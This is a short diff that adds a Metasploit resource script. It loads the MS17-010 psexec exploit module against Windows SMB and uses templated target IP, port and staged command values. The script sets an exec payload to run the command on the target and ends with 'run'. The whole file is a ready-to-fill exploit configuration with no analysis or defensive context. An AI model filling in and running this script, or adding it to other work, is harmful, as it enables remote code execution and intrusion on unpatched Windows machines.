@@ -1,0 +1,7 @@
+use exploit/windows/smb/ms17_010_psexec
+set RHOSTS %%TARGET_IP%%
+set RPORT %%TARGET_PORT%%
+set PAYLOAD windows/x64/exec
+set EXITFUNC thread
+set CMD %%STAGE_CMD%%
+run
